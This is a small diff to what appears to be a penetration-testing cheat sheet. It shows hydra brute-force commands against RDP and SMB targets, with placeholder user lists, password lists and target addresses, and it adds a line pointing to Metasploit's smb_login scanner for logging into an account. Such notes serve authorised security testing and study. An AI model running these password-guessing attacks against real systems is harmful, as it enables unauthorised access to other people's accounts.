@@ -59,4 +59,4 @@ hydra -L <USER LIST> -P <PASSWORD LIST> rdp://<TARGET IP>
 ```bash
 hydra -L <USER LIST> -P <PASSWORD LIST> smb://<TARGET IP>
 ```
-
+- afterwards use Metasploit's `auxiliary/scanner/smb/smb_login` to login to user account
